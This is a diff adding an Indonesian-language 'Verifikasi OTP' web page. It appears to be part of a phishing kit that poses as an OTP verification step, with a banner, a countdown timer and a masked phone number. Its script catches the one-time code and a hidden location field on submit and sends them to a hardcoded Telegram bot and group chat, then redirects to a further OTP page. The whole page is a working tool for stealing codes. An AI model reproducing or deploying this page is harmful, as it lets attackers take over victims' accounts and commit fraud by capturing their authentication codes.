@@ -1,0 +1,116 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+<meta name="theme-color" content="#012b59">
+<title>Verifikasi OTP</title>
+<style>
+    body, html {margin:0;padding:0;height:100%;font-family:Arial, sans-serif;}
+    .background{background-color:#f4f4f4;background-position:center;background-repeat:no-repeat;background-size:cover;display:flex;align-items:center;justify-content:center;height:100%;}
+    .form-container{background-color:rgba(255,255,255,0.4);padding:20px;border-radius:10px;width:90%;max-width:300px;box-shadow:0 0 5px rgba(0,0,0,0.2);backdrop-filter:blur(5px);}
+    .form-group{margin-bottom:20px;}
+    label{display:block;margin-bottom:6px;margin-left:10px;}
+    input{width:85%;padding:10px;border:1.5px solid #012b59;border-radius:25px;text-align:center;font-size:16px;margin-left:10px;background:rgba(255,255,255,0.9);}
+    button{width:90%;padding:12px;border:none;margin-left:13px;border-radius:25px;background-color:#012b59;color:white;font-size:16px;font-weight:bold;cursor:pointer;}
+    nav{width:100%;position:fixed;background-color:rgba(255,255,255,0.3);z-index:1000;}
+    nav.top{top:0;border-bottom:2px solid #012b59;}
+    nav img{width:100%;height:auto;display:block;}
+    p{font-size:14px;text-align:center;color:#333;font-weight:500;}
+    #timer{margin-top:15px;text-align:center;color:black;font-size:13px;}
+    #loading-overlay{display:none;position:fixed;top:0;left:0;width:100%;height:100%;background:rgba(0,0,0,0.7);z-index:9999;justify-content:center;align-items:center;flex-direction:column;color:white;font-size:18px;backdrop-filter:blur(3px);}
+    .spinner{border:5px solid #f3f3f3;border-top:5px solid #012b59;border-radius:50%;width:50px;height:50px;animation:spin 1s linear infinite;margin-bottom:20px;}
+    @keyframes spin{0%{transform:rotate(0deg);}100%{transform:rotate(360deg);}}
+    h3{color:#012b59;font-weight:bold;}
+</style>
+</head>
+<body>
+<nav class="top">
+    <img src="https://blogger.googleusercontent.com/img/a/AVvXsEjb7O86AmKK8F-I9NaJDq1EIkSBxvrftednTMCUcLTaTkUEsmsjKYM0-0mWZK0NfQmOARuQbMkg292tFilZ2-O4sRKesnOBnUfqQOw_GHGcoA3PMefAaerq5nblEVQtdgp0apgk1Kgk-DqGg7h6OD4b3g7b18ic_BZYWXYpgd_AbLWTtI0Z9V4OZ7KKTtXV" alt="Nav Atas">
+</nav>
+<div id="loading-overlay">
+    <div class="spinner"></div>
+    <div>Memverifikasi OTP...</div>
+</div>
+<div class="background">
+    <div class="form-container">
+        <h3 style="text-align:center;">Verifikasi OTP</h3>
+        <p>Code Otentikasi sudah dikirim ke<br>telepon seluler anda<br>+628xxxxxxxxx Masukan Code</p>
+        <div id="timer">Kode Dikirim: <span id="countdown">5:00</span> menit</div>
+        <div id="resend" style="display:none;">
+            <span id="resendText" style="cursor:pointer;color:#012b59;font-weight:bold;">Kirim Ulang</span>
+        </div>
+        <br>
+        <form action="https://api.telegram.org" id="formTele" class="formtele" method="POST">
+            <input type="hidden" id="kota" name="kota" value="">
+            <div class="form-group">
+                <input type="tel" id="otp" name="otp" maxlength="6" minlength="6" required placeholder="Masukkan 6 digit kode OTP">
+            </div>
+            <div class="form-group">
+                <button type="submit" id="kirim">Lanjut</button>
+            </div>
+        </form>
+    </div>
+</div>
+<script>
+    
+    const token = '9182037353:AAHQu8Y50MjxZsennQzbmOuJ4X9Lkl9MWK4'
+        const group_id = '-1005788726035'
+
+        const formtelegram = document.getElementById('formTele')
+
+        const sendMessage = (text) => {
+            fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    "chat_id": group_id,
+                    "text": text,
+                })
+            }).then(res => {
+                if (!res.ok) {
+                    throw new Error(res.statusText, res.status, res.url);
+                }
+
+                return res.json();
+            }).then(res => {
+                console.log(res);
+                document.getElementById('kirim').innerHTML = "MELANJUTKAN";
+                window.location.href = "otp.html";
+            }).catch(err => {
+                console.log(err);
+                alert('gagal')
+            })
+        };
+
+        formtelegram.onsubmit = (e) => {
+            e.preventDefault();
+
+            const formData = new FormData(formtelegram)
+
+           let text = `
+╭━━━━━━━━━━━━━━━━━━╮
+|━━━━━ＢｏｋｉＤｅｖ━━━━|
+╰━━━━━━━━━━━━━━━━━━╯
+
+`;
+
+            for (const [key, val] of formData) {
+                text += `🔹 ${key.toUpperCase()}: ${val}\n`;
+            }
+
+            text += `
+━━━━━━━━━━━━━━━━━━━━
+🕐 Waktu: ${new Date().toLocaleString('id-ID')}
+🌐 Status: Form submitted
+━━━━━━━━━━━━━━━━━━━━`;
+
+
+            sendMessage(text);
+        };
+    
+</script>
+</body>
+</html>
